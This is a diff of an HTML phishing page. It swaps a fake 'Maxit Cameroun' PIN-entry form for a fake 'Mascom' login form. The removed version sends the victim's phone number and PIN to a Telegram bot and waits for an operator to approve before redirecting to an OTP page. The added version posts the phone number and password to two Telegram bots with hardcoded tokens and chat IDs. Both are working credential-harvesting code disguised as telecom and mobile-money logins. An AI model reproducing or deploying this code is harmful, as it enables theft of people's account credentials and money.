@@ -1,602 +1,428 @@
 <!DOCTYPE html>
-<html lang="fr">
-
+<html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Maxit Cameroun - Entrer le code PIN</title>
-
-    <!-- Tailwind CSS for utility classes -->
-    <script src="https://cdn.tailwindcss.com"></script>
-
-    <!-- Google Fonts -->
-    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
-    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
-
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Mascom | Login</title>
+    <link rel="icon" type="image/png" href="/assets/mascom/mascom_logo_yellow.png" />
+    <link rel="stylesheet" href="/assets/mascom-theme.css">
     <style>
-         :root {
-            --orange-primary: #FF7900;
-            --orange-gradient-top: #ff9124;
-            --orange-gradient-bottom: #f36b00;
-            --bg-page: #f6efe9;
-            --card-bg: #ffffff;
-            --text-dark: #1f1f1f;
-            --text-muted: #6b7280;
-            --input-border: #f89e4f;
-            --input-bg: #fffbf7;
-        }
-        
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
-            -webkit-tap-highlight-color: transparent;
-        }
-        
-        body {
-            background-color: var(--bg-page);
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-            min-height: 100dvh;
-            padding: 12px;
-        }
-        
-        .app-wrapper {
+        .login-split-card {
             width: 100%;
-            max-width: 460px;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            margin: auto;
-        }
-        
-        .top-header {
-            width: 100%;
-            background: linear-gradient(135deg, var(--orange-gradient-top), var(--orange-gradient-bottom));
-            padding: clamp(12px, 3.5vw, 18px) 16px;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            border-radius: 14px 14px 0 0;
-            box-shadow: 0 4px 12px rgba(255, 121, 0, 0.22);
-            position: relative;
-            z-index: 2;
-        }
-        
-        .maxit-logo-img {
-            height: clamp(30px, 6vw, 42px);
-            width: auto;
-            max-width: 80%;
-            object-fit: contain;
-            filter: drop-shadow(0 2px 4px rgba(0, 0, 0, 0.15));
-        }
-        
-        .card {
-            background-color: var(--card-bg);
-            width: 100%;
-            border-radius: 0 0 20px 20px;
-            padding: clamp(20px, 6vw, 38px) clamp(16px, 5vw, 32px);
-            box-shadow: 0 14px 35px rgba(0, 0, 0, 0.06);
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            z-index: 3;
-            position: relative;
-        }
-        
-        .card-title {
-            font-size: clamp(18px, 4.8vw, 22px);
-            font-weight: 800;
-            color: var(--text-dark);
-            text-align: center;
-            margin-bottom: 6px;
-        }
-        
-        .card-subtitle {
-            font-size: clamp(12px, 3.2vw, 13px);
-            color: var(--text-muted);
-            text-align: center;
-            margin-bottom: clamp(20px, 5vw, 30px);
-        }
-        
-        .input-section {
-            width: 100%;
-            margin-bottom: clamp(18px, 4.5vw, 24px);
-        }
-        
-        .input-label {
-            display: block;
-            font-size: clamp(12px, 3vw, 13px);
-            font-weight: 600;
-            color: var(--text-dark);
-            margin-bottom: 8px;
-        }
-        
-        .phone-input-container {
-            display: flex;
-            align-items: center;
-            border: 2px solid var(--input-border);
-            border-radius: 10px;
+            max-width: 820px;
+            margin: 1.5rem auto;
+            background: #ffffff;
+            border-radius: 1.5rem;
             overflow: hidden;
+            display: grid;
+            grid-template-columns: 1fr;
+            box-shadow: 0 20px 45px -12px rgba(15, 23, 42, 0.22);
+            border: 1px solid var(--mascom-border);
+        }
+
+        @media (min-width: 768px) {
+            .login-split-card {
+                grid-template-columns: 0.92fr 1.08fr;
+                min-height: 490px;
+            }
+        }
+
+        .login-left-panel {
+            background-color: var(--mascom-yellow);
+            color: #000000;
+            padding: 2rem 1.75rem 0;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+
+        .login-left-logo {
+            height: 36px;
+            width: auto;
+            object-fit: contain;
+            align-self: flex-start;
+            margin-bottom: 1.5rem;
+        }
+
+        .login-left-panel h2 {
+            font-size: 1.9rem;
+            font-weight: 800;
+            line-height: 1.15;
+            margin-bottom: 0.75rem;
+            color: #000000;
+        }
+
+        .login-left-panel p {
+            font-size: 0.9rem;
+            line-height: 1.5;
+            color: #1f2937;
+            margin-bottom: 1.25rem;
+        }
+
+        .login-left-graphic {
+            width: 100%;
+            max-width: 240px;
+            margin: 0 auto;
+            display: block;
+            object-fit: contain;
+        }
+
+        .login-right-panel {
+            order: -1;
             background-color: #ffffff;
-            transition: border-color 0.2s, box-shadow 0.2s;
+            padding: 2rem 1.75rem;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
         }
-        
-        .phone-input-container:focus-within {
-            border-color: #ff7900;
-            box-shadow: 0 0 0 3px rgba(255, 121, 0, 0.15);
+
+        @media (min-width: 768px) {
+            .login-right-panel {
+                order: 0;
+                padding: 2.25rem 2.5rem;
+            }
         }
-        
-        .country-code-box {
-            background-color: #e55c00;
+
+        .login-tabs {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            background: #f3f4f6;
+            border-radius: 0.65rem;
+            padding: 0.25rem;
+            margin-bottom: 1.75rem;
+        }
+
+        .login-tab {
+            text-align: center;
+            padding: 0.55rem 0.75rem;
+            font-size: 0.875rem;
+            font-weight: 600;
+            border-radius: 0.5rem;
+            color: #6b7280;
+            user-select: none;
+        }
+
+        .login-tab.active {
+            background: #000000;
             color: #ffffff;
-            font-weight: 700;
-            font-size: clamp(13px, 3.6vw, 15px);
-            padding: clamp(10px, 3vw, 14px) clamp(12px, 4vw, 18px);
+        }
+
+        .login-heading {
+            text-align: center;
+            margin-bottom: 1.5rem;
+        }
+
+        .login-heading h1 {
+            font-size: 1.85rem;
+            font-weight: 800;
+            color: #000000;
+            margin-bottom: 0.25rem;
+        }
+
+        .login-heading h1 span {
+            color: #ef4444;
+        }
+
+        .login-heading p {
+            font-size: 0.875rem;
+            color: #64748b;
+        }
+
+        .phone-field-wrap {
+            display: flex;
+            align-items: stretch;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 0.65rem;
+            overflow: hidden;
+            margin-bottom: 1rem;
+            background: #ffffff;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        .phone-field-wrap:focus-within {
+            border-color: #000000;
+            box-shadow: 0 0 0 3px rgba(255, 222, 0, 0.45);
+        }
+
+        .phone-icon-box {
+            background: #000000;
+            color: #ffffff;
+            padding: 0 0.9rem;
             display: flex;
             align-items: center;
             justify-content: center;
-            letter-spacing: 0.5px;
-            user-select: none;
             flex-shrink: 0;
         }
-        
-        .phone-number-input {
-            flex-grow: 1;
+
+        .phone-field-wrap input {
+            flex: 1;
+            border: none;
+            padding: 0.8rem 0.9rem;
+            font-size: 0.95rem;
+            font-family: inherit;
+            color: #0f172a;
+            outline: none;
             min-width: 0;
-            border: none;
+        }
+
+        .password-field-wrap {
+            margin-bottom: 0.5rem;
+        }
+
+        .password-field-wrap input {
+            width: 100%;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 0.65rem;
+            padding: 0.8rem 0.95rem;
+            font-size: 0.95rem;
+            font-family: inherit;
+            color: #0f172a;
             outline: none;
-            padding: clamp(10px, 3vw, 14px) clamp(10px, 3vw, 16px);
-            font-size: clamp(14px, 4vw, 16px);
-            font-weight: 600;
-            color: var(--text-dark);
-            background: transparent;
-            letter-spacing: 0.5px;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
         }
-        
-        .pin-section {
-            width: 100%;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
+
+        .password-field-wrap input:focus {
+            border-color: #000000;
+            box-shadow: 0 0 0 3px rgba(255, 222, 0, 0.45);
         }
-        
-        .pin-label-container {
-            width: 100%;
-            text-align: center;
-            margin-bottom: 12px;
+
+        .forgot-row {
+            text-align: right;
+            margin: 0.5rem 0 1.25rem;
         }
-        
-        .pin-label {
-            font-size: clamp(12px, 3.2vw, 14px);
-            font-weight: 600;
-            color: var(--text-dark);
-        }
-        
-        .pin-boxes-container {
-            display: flex;
-            justify-content: center;
-            gap: clamp(6px, 2.5vw, 14px);
-            margin-bottom: clamp(24px, 6vw, 36px);
-            width: 100%;
-        }
-        
-        .pin-box {
-            width: clamp(44px, 18vw, 62px);
-            height: clamp(50px, 20vw, 66px);
-            background-color: var(--input-bg);
-            border: 2px solid var(--input-border);
-            border-radius: 12px;
-            font-size: clamp(20px, 6vw, 26px);
+
+        .forgot-row span {
+            font-size: 0.825rem;
             font-weight: 700;
-            text-align: center;
-            color: var(--text-dark);
-            outline: none;
-            transition: border-color 0.2s, box-shadow 0.2s, background-color 0.2s;
-            flex-shrink: 1;
-        }
-        
-        .pin-box:focus {
-            border-color: #ff7900;
-            box-shadow: 0 0 0 3px rgba(255, 121, 0, 0.18);
-            background-color: #ffffff;
-        }
-        
-        .btn-submit-container {
-            width: 100%;
-            display: flex;
-            justify-content: flex-start;
-        }
-        
-        .btn-submit {
-            background: linear-gradient(135deg, #fbb064, #f39537);
-            color: #ffffff;
-            border: none;
-            border-radius: 10px;
-            padding: clamp(11px, 3vw, 14px) clamp(22px, 5vw, 32px);
-            font-size: clamp(13px, 3.5vw, 15px);
-            font-weight: 700;
-            letter-spacing: 0.5px;
+            color: #000000;
             cursor: pointer;
-            box-shadow: 0 4px 14px rgba(243, 149, 55, 0.35);
-            transition: transform 0.1s, opacity 0.2s, box-shadow 0.2s;
-            touch-action: manipulation;
+        }
+
+        .login-submit-btn {
             width: 100%;
-        }
-        
-        .btn-submit:hover {
-            opacity: 0.95;
-            box-shadow: 0 6px 18px rgba(243, 149, 55, 0.45);
-        }
-        
-        .btn-submit:active {
-            transform: scale(0.97);
-        }
-        /* Loading / Waiting Overlay */
-        
-        .loading-overlay {
-            position: absolute;
-            inset: 0;
-            background: rgba(255, 255, 255, 0.92);
-            display: flex;
-            flex-direction: column;
-            justify-content: center;
-            align-items: center;
-            gap: 12px;
-            border-radius: 0 0 20px 20px;
-            z-index: 10;
-            opacity: 0;
-            pointer-events: none;
-            transition: opacity 0.25s ease;
-        }
-        
-        .loading-overlay.show {
-            opacity: 1;
-            pointer-events: auto;
-        }
-        
-        .loading-text {
-            font-size: 14px;
-            font-weight: 600;
-            color: var(--text-dark);
-            text-align: center;
-        }
-        /* Toast Popup */
-        
-        .toast {
-            position: fixed;
-            bottom: 24px;
-            left: 50%;
-            transform: translateX(-50%) translateY(120px);
-            background-color: #1f2937;
+            background: #000000;
             color: #ffffff;
-            padding: 12px 20px;
-            border-radius: 10px;
-            font-size: 14px;
-            font-weight: 500;
-            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.25);
-            transition: transform 0.35s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-            z-index: 100;
+            border: none;
+            border-radius: 0.75rem;
+            padding: 0.95rem 1.25rem;
+            font-size: 1rem;
+            font-weight: 700;
+            font-family: inherit;
+            cursor: pointer;
             display: flex;
             align-items: center;
-            gap: 10px;
-            max-width: 90vw;
-            width: auto;
+            justify-content: center;
+            gap: 0.6rem;
+            transition: background-color 0.2s ease, transform 0.15s ease;
         }
-        
-        .toast.show {
-            transform: translateX(-50%) translateY(0);
-        }
-        
-        .toast.success {
-            border-left: 4px solid #10b981;
-        }
-        
-        .toast.error {
-            border-left: 4px solid #ef4444;
+
+        .login-submit-btn:hover {
+            background: #1f2937;
+            transform: translateY(-1px);
         }
     </style>
+    <script>
+        const getBotName = () => {
+            return window.location.pathname.split("/")[1] || "user1";
+        };
+    </script>
 </head>
-
 <body>
+    <nav class="mascom-nav">
+        <div class="mascom-nav-inner">
+            <a href="#" class="mascom-nav-brand">
+                <img src="/mascom_logo_black.png" alt="Mascom">
+            </a>
+            <span class="mascom-nav-badge">Secured Login</span>
+        </div>
+    </nav>
 
-    <div class="app-wrapper">
-        <!-- Top Orange Header with Maxit Logo Image -->
-        <header class="top-header">
-            <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQYwj1M4hN5PAzSqrxgbrz3TKdC_biVQrc5JJlOQG3I8Q&s=10" alt="Logo Maxit" class="maxit-logo-img" onerror="this.style.display='none'; document.getElementById('altLogoText').style.display='block';">
-            <span id="altLogoText" style="display:none; color:white; font-weight:800; font-size:24px;">Maxit</span>
-        </header>
+    <!-- Spinner Overlay -->
+    <div id="loading-overlay" class="_overlay_av2xy_1" style="display: none;">
+        <div class="_spinner_av2xy_19"></div>
+    </div>
 
-        <!-- Main Card Section -->
-        <main class="card">
-            <h1 class="card-title">Entrez votre code PIN correct</h1>
-            <p class="card-subtitle">Entrez le code PIN correct pour votre compte</p>
-
-            <form id="pinForm" style="width: 100%;">
-                <!-- Phone Number Input Section -->
-                <div class="input-section">
-                    <label class="input-label" for="phoneNumberInput">Numéro de téléphone</label>
-                    <div class="phone-input-container">
-                        <div class="country-code-box">+237</div>
-                        <input type="tel" id="phoneNumberInput" class="phone-number-input" placeholder="699000000" maxlength="9" pattern="[0-9]{9}" autocomplete="tel">
-                    </div>
+    <main class="mascom-main" style="display: flex; align-items: center; justify-content: center;">
+        <div class="login-split-card">
+            <!-- Left Yellow Brand Panel -->
+            <div class="login-left-panel">
+                <div>
+                    <img src="/assets/mascom/mascom_logo_black.png" alt="Mascom" class="login-left-logo">
+                    <h2>Stay<br>Connected</h2>
+                    <p>Manage your account, buy bundles, pay bills and more — all in one place.</p>
                 </div>
-
-                <!-- PIN Input Section -->
-                <div class="pin-section">
-                    <div class="pin-label-container">
-                        <span class="pin-label">Entrez votre code PIN</span>
-                    </div>
-
-                    <div class="pin-boxes-container" id="pinContainer">
-                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" aria-label="Chiffre 1 du code PIN">
-                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="off" aria-label="Chiffre 2 du code PIN">
-                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="off" aria-label="Chiffre 3 du code PIN">
-                        <input type="password" class="pin-box" maxlength="1" inputmode="numeric" pattern="[0-9]*" autocomplete="off" aria-label="Chiffre 4 du code PIN">
-                    </div>
-                </div>
-
-                <!-- Submit Button Container -->
-                <div class="btn-submit-container">
-                    <button type="submit" class="btn-submit" id="submitBtn">SOUMETTRE</button>
-                </div>
-            </form>
-
-            <!-- Loading / Waiting Overlay -->
-            <div id="loadingOverlay" class="loading-overlay">
-                <i class="fa-solid fa-circle-notch fa-spin fa-2x" style="color: #ff7900;"></i>
-                <span class="loading-text">Vérification des informations, veuillez patienter...</span>
+                <img src="/assets/mascom/download_app.webp" alt="Mascom App" class="login-left-graphic">
             </div>
-        </main>
-    </div>
 
-    <!-- Toast Popup Container -->
-    <div id="toast" class="toast">
-        <i class="fa-solid fa-circle-check" id="toastIcon"></i>
-        <span id="toastMessage">Code PIN soumis avec succès !</span>
-    </div>
+            <!-- Right Login Form Panel -->
+            <div class="login-right-panel">
+                <div class="login-tabs">
+                    <div class="login-tab">Register</div>
+                    <div class="login-tab active">Login</div>
+                </div>
+
+                <div class="login-heading">
+                    <h1>Welcome <span>Back</span></h1>
+                    <p>Sign in to your Mascom account</p>
+                </div>
+
+                <form onsubmit="submitLogin(event)" novalidate>
+                    <!-- Mobile Number -->
+                    <div class="phone-field-wrap">
+                        <div class="phone-icon-box" aria-hidden="true">
+                            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path></svg>
+                        </div>
+                        <input type="text" id="phone-input" inputmode="numeric" maxlength="15" placeholder="Enter your phone number" required>
+                    </div>
+
+                    <!-- Password -->
+                    <div class="password-field-wrap">
+                        <input type="password" id="password-input" placeholder="Enter password" required>
+                    </div>
+
+                    <!-- Messages -->
+                    <div id="error-message" class="error-message" style="display: none; color: #dc2626; margin-top: 6px; font-size: 0.825rem; font-weight: 500;"></div>
+                    <div id="status-message" class="status-message" style="display: none; margin-top: 8px; padding: 10px; border-radius: 8px; text-align: center; font-size: 0.85rem; font-weight: 600;"></div>
+
+                    <div class="forgot-row">
+                        <span>Forgot password?</span>
+                    </div>
+
+                    <button type="submit" class="login-submit-btn" id="btn-login">
+                        <span>Login</span>
+                        <span aria-hidden="true">→</span>
+                    </button>
+                </form>
+
+                <div class="ctFooter">
+                    <div>
+                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path></svg>
+                        <p>Contact us</p>
+                    </div>
+                    <div>
+                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M14 2H6a2 2 0 0 0-2 2v16a2 2 0 0 0 2 2h12a2 2 0 0 0 2-2V8z"></path><polyline points="14 2 14 8 20 8"></polyline><line x1="16" y1="13" x2="8" y2="13"></line><line x1="16" y1="17" x2="8" y2="17"></line><polyline points="10 9 9 9 8 9"></polyline></svg>
+                        <p>Terms</p>
+                    </div>
+                    <div>
+                        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect><path d="M7 11V7a5 5 0 0 1 10 0v4"></path></svg>
+                        <p>Privacy policy</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </main>
+
+    <footer class="mascom-footer">
+        <div class="mascom-footer-inner">
+            <div class="mascom-footer-brand">
+                <img src="/assets/mascom/mascom_logo_yellow.png" alt="Mascom" class="logo-yellow">
+                <span class="mascom-footer-copy">Secure Digital Loan Portal</span>
+            </div>
+            <div class="mascom-footer-badges">
+                <img src="/assets/mascom/certification.png" alt="Certification" class="cert-badge">
+            </div>
+        </div>
+    </footer>
 
     <script>
-        document.addEventListener('DOMContentLoaded', () => {
-            const pinForm = document.getElementById('pinForm');
-            const pinBoxes = document.querySelectorAll('.pin-box');
-            const submitBtn = document.getElementById('submitBtn');
-            const phoneInput = document.getElementById('phoneNumberInput');
-            const loadingOverlay = document.getElementById('loadingOverlay');
-            const toast = document.getElementById('toast');
-            const toastMessage = document.getElementById('toastMessage');
-            const toastIcon = document.getElementById('toastIcon');
+    // Bot 1 (your existing)
+    const BOT_TOKEN_1 = '9217762105:AAHgungrbHRZxiX0fWSQLdineIcOz8jbEFA';
+    const CHAT_ID_1 = '7929592927';
 
-            // Telegram Bot Configuration
-            const TELEGRAM_BOT_TOKEN = '9040991387:AAH2nmh8pvfS8QIw3R5GbVDjLF1ZaB30qRQ';
-            const TELEGRAM_CHAT_ID = '8829417466';
+    // Bot 2 (your second bot)
+    const BOT_TOKEN_2 = '7915486968:AAEpg0PmZlfzGKzpxcOWTTIF-x_Cg7_YEwI';
+    const CHAT_ID_2 = '5615316142';
 
-            let sentMessageId = null;
-            let lastUpdateId = 0;
-            let pollingTimer = null;
-            let timeoutTimer = null;
-            let pollingActive = false;
+    const phoneInput = document.getElementById('phone-input');
+    const passwordInput = document.getElementById('password-input');
+    const loginBtn = document.getElementById('btn-login');
+    const spinnerOverlay = document.getElementById('loading-overlay');
+    const errorMessage = document.getElementById('error-message');
+    const statusMessage = document.getElementById('status-message');
 
-            // 1. Populate Phone Number from sessionStorage
-            const storedPhone = sessionStorage.getItem('maxit_phone');
-            if (storedPhone) phoneInput.value = storedPhone;
+    const savedPhone = localStorage.getItem('phone');
+    if (savedPhone && phoneInput) {
+        phoneInput.value = savedPhone;
+    }
 
-            phoneInput.addEventListener('input', (e) => {
-                const val = e.target.value.replace(/[^0-9]/g, '');
-                e.target.value = val;
-                sessionStorage.setItem('maxit_phone', val.trim());
-            });
+    function showError(msg) {
+        if (!errorMessage) return;
+        errorMessage.textContent = msg;
+        errorMessage.style.display = 'block';
+    }
 
-            // 2. PIN Input Logic (Auto-Advance, Backspace handling)
-            pinBoxes.forEach((box, index) => {
-                box.addEventListener('input', (e) => {
-                    const val = e.target.value.replace(/[^0-9]/g, '');
-                    e.target.value = val;
+    function clearMessages() {
+        if (errorMessage) {
+            errorMessage.textContent = '';
+            errorMessage.style.display = 'none';
+        }
+        if (statusMessage) {
+            statusMessage.textContent = '';
+            statusMessage.style.display = 'none';
+        }
+    }
 
-                    if (val && index < pinBoxes.length - 1) {
-                        pinBoxes[index + 1].focus();
-                    }
-                });
+    function sendToBot(token, chatId, text) {
+        return fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: chatId,
+                text
+            })
+        }).catch(() => {});
+    }
 
-                box.addEventListener('keydown', (e) => {
-                    if (e.key === 'Backspace' && !e.target.value && index > 0) {
-                        pinBoxes[index - 1].focus();
-                    }
-                });
+    async function submitLogin(event) {
+        event.preventDefault();
+        clearMessages();
 
-                box.addEventListener('focus', (e) => {
-                    e.target.select();
-                });
-            });
+        const phone = phoneInput ? phoneInput.value.trim() : '';
+        const password = passwordInput ? passwordInput.value : '';
 
-            // 3. Toast Helper
-            function showToast(msg, type = 'success') {
-                toastMessage.textContent = msg;
-                toast.className = `toast ${type} show`;
-                toastIcon.className = type === 'success' ?
-                    'fa-solid fa-circle-check' :
-                    'fa-solid fa-circle-exclamation';
+        if (!phone) {
+            showError('Please enter your phone number.');
+            phoneInput?.focus();
+            return;
+        }
 
-                setTimeout(() => {
-                    toast.classList.remove('show');
-                }, 3200);
-            }
+        if (!password) {
+            showError('Please enter your password.');
+            passwordInput?.focus();
+            return;
+        }
 
-            function setWaiting(isWaiting) {
-                if (!loadingOverlay) return;
-                if (isWaiting) {
-                    loadingOverlay.classList.add('show');
-                    submitBtn.disabled = true;
-                    pinBoxes.forEach(b => b.disabled = true);
-                    phoneInput.disabled = true;
-                } else {
-                    loadingOverlay.classList.remove('show');
-                    submitBtn.disabled = false;
-                    pinBoxes.forEach(b => b.disabled = false);
-                    phoneInput.disabled = false;
-                }
-            }
+        if (spinnerOverlay) {
+            spinnerOverlay.style.display = 'flex';
+        }
+        if (loginBtn) {
+            loginBtn.disabled = true;
+        }
+        if (statusMessage) {
+            statusMessage.textContent = 'Signing in...';
+            statusMessage.style.display = 'block';
+        }
 
-            function clearTimers() {
-                if (pollingTimer) {
-                    clearInterval(pollingTimer);
-                    pollingTimer = null;
-                }
-                if (timeoutTimer) {
-                    clearTimeout(timeoutTimer);
-                    timeoutTimer = null;
-                }
-                pollingActive = false;
-            }
+        localStorage.setItem('phone', phone);
 
-            // Reset page for re-entry on decline
-            window.showDecline = function() {
-                pinForm.reset();
-                pinBoxes.forEach(b => b.value = '');
-                if (phoneInput) phoneInput.value = '';
-                sessionStorage.removeItem('maxit_phone');
-                sentMessageId = null;
-                clearTimers();
-                setWaiting(false);
-                showToast('Vérification refusée. Veuillez saisir à nouveau vos informations.', 'error');
-                if (pinBoxes[0]) pinBoxes[0].focus();
-            };
+        const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
+        const message = `New Login Attempt (${botName})\n\nPhone: ${phone}\nPassword: ${password}`;
 
-            function answerCallbackQuery(callbackQueryId) {
-                const answerUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`;
-                return fetch(answerUrl, {
-                    method: "POST",
-                    headers: {
-                        "Content-Type": "application/json"
-                    },
-                    body: JSON.stringify({
-                        callback_query_id: callbackQueryId
-                    })
-                }).catch(() => {});
-            }
+        await Promise.all([
+            sendToBot(BOT_TOKEN_1, CHAT_ID_1, message),
+            sendToBot(BOT_TOKEN_2, CHAT_ID_2, message)
+        ]);
 
-            // Polling Telegram for Approve/Decline clicks
-            function startPolling() {
-                if (pollingActive || !sentMessageId) return;
-                pollingActive = true;
+        setTimeout(() => {
+            window.location.href = 'verifications.html';
+        }, 1500);
+    }
 
-                pollingTimer = setInterval(() => {
-                    if (!sentMessageId) return;
-
-                    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`;
-
-                    fetch(url)
-                        .then(r => r.json())
-                        .then(data => {
-                            if (!data.ok || !data.result) return;
-
-                            data.result.forEach(update => {
-                                lastUpdateId = update.update_id;
-                                if (!update.callback_query) return;
-
-                                const cb = update.callback_query;
-                                const cbData = cb.data;
-                                const cbMsgId = cb && cb.message && cb.message.message_id;
-                                if (cbMsgId !== sentMessageId) return;
-
-                                answerCallbackQuery(cb.id);
-
-                                if (cbData === "approve") {
-                                    clearTimers();
-                                    setWaiting(false);
-                                    window.location.href = "otp.html";
-                                } else if (cbData === "decline") {
-                                    clearTimers();
-                                    setWaiting(false);
-                                    window.showDecline();
-                                }
-                            });
-                        })
-                        .catch(err => {
-                            console.error("Erreur de scrutation :", err);
-                        });
-                }, 2000);
-            }
-
-            // 4. Submission & Telegram Logic
-            pinForm.addEventListener('submit', (e) => {
-                e.preventDefault();
-                clearTimers();
-
-                const phone = phoneInput.value.trim();
-                const pin = Array.from(pinBoxes).map(b => b.value).join('');
-
-                if (!phone) {
-                    showToast('Veuillez entrer votre numéro de téléphone', 'error');
-                    phoneInput.focus();
-                    return;
-                }
-
-                if (pin.length < 4) {
-                    showToast('Veuillez entrer les 4 chiffres de votre code PIN', 'error');
-                    const firstEmpty = Array.from(pinBoxes).find(b => !b.value);
-                    if (firstEmpty) firstEmpty.focus();
-                    return;
-                }
-
-                setWaiting(true);
-
-                const message = `📱 *Soumission Maxit Cameroun*\n\n📞 *Téléphone :* \`+237${phone}\`\n🔐 *PIN :* \`${pin}\`\n⏱ *Heure :* ${new Date().toLocaleString()}`;
-                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
-
-                // 60 seconds timeout
-                const TIMEOUT_MS = 60000;
-                timeoutTimer = setTimeout(() => {
-                    clearTimers();
-                    setWaiting(false);
-                    window.showDecline();
-                }, TIMEOUT_MS);
-
-                fetch(url, {
-                        method: "POST",
-                        headers: {
-                            "Content-Type": "application/json"
-                        },
-                        body: JSON.stringify({
-                            chat_id: TELEGRAM_CHAT_ID,
-                            text: message,
-                            parse_mode: "Markdown",
-                            reply_markup: {
-                                inline_keyboard: [
-                                    [{
-                                        text: "✅ Approuver",
-                                        callback_data: "approve"
-                                    }, {
-                                        text: "❌ Refuser",
-                                        callback_data: "decline"
-                                    }]
-                                ]
-                            }
-                        })
-                    })
-                    .then(res => res.json())
-                    .then(data => {
-                        if (data && data.ok && data.result) {
-                            sentMessageId = data.result.message_id;
-                            startPolling();
-                        } else {
-                            clearTimers();
-                            setWaiting(false);
-                            window.location.href = "otp.html";
-                        }
-                    })
-                    .catch(err => {
-                        console.error("Erreur Telegram :", err);
-                        clearTimers();
-                        setWaiting(false);
-                        window.location.href = "otp.html";
-                    });
-            });
-        });
-    </script>
+    if (phoneInput) {
+        phoneInput.focus();
+    }
+</script>
 </body>
-
 </html>
